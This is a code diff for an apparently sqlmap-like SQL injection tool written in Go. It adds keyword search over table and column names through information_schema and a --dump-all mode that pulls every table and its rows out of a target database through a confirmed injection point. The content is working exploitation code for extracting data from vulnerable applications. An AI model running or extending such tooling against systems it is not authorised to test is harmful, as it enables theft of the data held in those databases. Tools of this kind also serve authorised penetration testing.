@@ -30,6 +30,68 @@ type Enumerator struct {
 	Target *target.Target
 }
 
+// searchLike wraps a LIKE pattern so a DBMS-specific escape does not change the
+// statement shape. `%` and `_` stay wildcards, which is what --search wants.
+func searchLike(pat string) string { return "'" + strings.ReplaceAll(pat, "'", "''") + "'" }
+
+// searchTokens splits `--search a,b` and `--search a b` the same way.
+func searchTokens(v string) []string {
+	var out []string
+	for _, f := range strings.FieldsFunc(v, func(r rune) bool { return r == ',' || r == ' ' || r == ';' }) {
+		if f != "" {
+			out = append(out, f)
+		}
+	}
+	return out
+}
+
+// runSearch implements `--search`: look for these tokens in table and column
+// names (and in the statements sqlmap would call "banner"/comment columns when
+// `-C` narrows it). Results are appended to the enumeration and logged, so the
+// operator sees the same discovery sqlmap prints.
+func (e *Enumerator) runSearch(ctx context.Context, d dialect, scope string, pt target.Point, out *Enumeration, get func(string) (string, error)) {
+	tokens := searchTokens(e.Opts.Raw["search"])
+	if len(tokens) == 0 {
+		e.Log.Warnf("--search given without any search term")
+		return
+	}
+	// Table names first: the cheap query and the most useful hit.
+	q := fmt.Sprintf("SELECT %s FROM information_schema.tables WHERE table_schema=databases() AND ("+
+		"%s)", d.concat("table_name"), strings.Join(likeOr("table_name", tokens, d.dbms), " OR "))
+	if v, err := get(q); err == nil && strings.TrimSpace(v) != "" {
+		names := splitClean(v)
+		out.SearchTables = append(out.SearchTables, names...)
+		e.Log.Infof("tables matching %s: %s", strings.Join(tokens, ","), strings.Join(names, ", "))
+	}
+	if len(out.SearchTables) == 0 {
+		return
+	}
+	for _, tbl := range out.SearchTables {
+		cq := fmt.Sprintf("SELECT %s FROM information_schema.columns WHERE table_schema=databases() AND table_name=%s AND (%s)",
+			d.concat("column_name"), searchLike(tbl), strings.Join(likeOr("column_name", tokens, d.dbms), " OR "))
+		if v, err := get(cq); err == nil && strings.TrimSpace(v) != "" {
+			cols := splitClean(v)
+			out.Extra["search_columns_"+tbl] = strings.Join(cols, ",")
+			e.Log.Infof("columns in %s matching %s: %s", tbl, strings.Join(tokens, ","), strings.Join(cols, ", "))
+		}
+	}
+}
+
+// likeOr renders `col LIKE '%tok%' OR ...` for the dialect's concatenation.
+func likeOr(col string, tokens []string, dbms string) []string {
+	out := make([]string, 0, len(tokens))
+	for _, t := range tokens {
+		pat := "%" + t + "%"
+		if strings.EqualFold(dbms, "MySQL") || strings.EqualFold(dbms, "MariaDB") {
+			// MySQL also matches the token inside a longer name via LIKE.
+			out = append(out, col+" LIKE "+searchLike(pat))
+			continue
+		}
+		out = append(out, "LOWER("+col+") LIKE LOWER("+searchLike(pat)+")")
+	}
+	return out
+}
+
 // per-DBMS query fragments
 type dialect struct {
 	dbms      string
@@ -78,12 +140,23 @@ func dialectFor(dbms string) dialect {
 
 // Enumeration is the collected result, ready for JSON output.
 type Enumeration struct {
-	DBMS      string            `json:"dbms"`
-	Databases []string          `json:"databases,omitempty"`
-	Tables    []string          `json:"tables,omitempty"`
-	Columns   []string          `json:"columns,omitempty"`
-	Rows      [][]string        `json:"rows,omitempty"`
-	Extra     map[string]string `json:"extra,omitempty"`
+	DBMS      string     `json:"dbms"`
+	Databases []string   `json:"databases,omitempty"`
+	Tables    []string   `json:"tables,omitempty"`
+	Columns   []string   `json:"columns,omitempty"`
+	Rows      [][]string `json:"rows,omitempty"`
+	// SearchTables holds table names matched by --search.
+	SearchTables []string `json:"search_tables,omitempty"`
+	// TablesDump collects --dump-all output: one entry per table.
+	TablesDump []TableDump       `json:"tables_dump,omitempty"`
+	Extra      map[string]string `json:"extra,omitempty"`
+}
+
+// TableDump is the shape --dump-all produces for one table.
+type TableDump struct {
+	Table   string     `json:"table"`
+	Columns []string   `json:"columns"`
+	Rows    [][]string `json:"rows"`
 }
 
 // Run performs the requested enumeration goals against a finding.
@@ -124,7 +197,7 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 	if scope == "" {
 		scope = "public"
 	}
-	if e.Opts.EnumDBS {
+	if e.Opts.EnumDBS || rawTruthy(e.Opts.Raw["get-dbs"]) {
 		v, err := get(query("databases", d.dbms, scope, ""))
 		if err != nil {
 			return out, fmt.Errorf("database enumeration failed: %w", err)
@@ -132,7 +205,9 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		out.Databases = splitClean(v)
 		e.Log.Infof("databases: %s", strings.Join(out.Databases, ", "))
 	}
-	if e.Opts.EnumTables || e.Opts.EnumColumns || e.Opts.Dump {
+	if e.Opts.EnumTables || e.Opts.EnumColumns || e.Opts.Dump ||
+		rawTruthy(e.Opts.Raw["get-tables"]) || rawTruthy(e.Opts.Raw["dump-all"]) ||
+		rawTruthy(e.Opts.Raw["search"]) || rawTruthy(e.Opts.Raw["get-columns"]) {
 		v, err := get(query("tables", d.dbms, scope, ""))
 		if err != nil {
 			return out, fmt.Errorf("table enumeration failed: %w", err)
@@ -148,6 +223,32 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		out.Columns = splitClean(v)
 		e.Log.Infof("columns in %s: %s", e.Opts.Table, strings.Join(out.Columns, ", "))
 	}
+	if rawTruthy(e.Opts.Raw["search"]) {
+		e.runSearch(ctx, d, scope, *pt, out, get)
+	}
+	// --dump-all: every table in the current database, dumped. This is the one
+	// flag whose whole point is to be indiscriminate, so it is implemented as
+	// exactly that rather than as a per-table loop the caller has to spell out.
+	if rawTruthy(e.Opts.Raw["dump-all"]) && !e.Opts.Dump {
+		for _, tbl := range out.Tables {
+			v, err := get(query("columns", d.dbms, scope, tbl))
+			if err != nil {
+				e.Log.Warnf("columns of %s: %v", tbl, err)
+				continue
+			}
+			cols := splitClean(v)
+			if len(cols) == 0 {
+				continue
+			}
+			rows, err := e.dumpRows(ctx, *pt, d, scope, tbl, cols, get)
+			if err != nil {
+				e.Log.Warnf("dump of %s: %v", tbl, err)
+				continue
+			}
+			out.TablesDump = append(out.TablesDump, TableDump{Table: tbl, Columns: cols, Rows: rows})
+			e.Log.Infof("dumped %s: %d row(s)", tbl, len(rows))
+		}
+	}
 	if e.Opts.Dump && e.Opts.Table != "" && len(out.Columns) > 0 {
 		rows, err := e.dumpRows(ctx, *pt, d, scope, e.Opts.Table, out.Columns, get)
 		if err != nil {
@@ -156,6 +257,16 @@ func (e *Enumerator) Run(ctx context.Context, f detect.Finding) (*Enumeration, e
 		out.Rows = rows
 	}
 	return out, nil
+}
+
+// rawTruthy reads a boolean from the compatibility store (Raw), where values
+// arrive as "true"/"1"/"" depending on how the flag was written.
+func rawTruthy(v string) bool {
+	switch strings.ToLower(strings.TrimSpace(v)) {
+	case "", "0", "false", "no", "off":
+		return false
+	}
+	return true
 }
 
 func pointFor(t *target.Target, f detect.Finding) *target.Point {
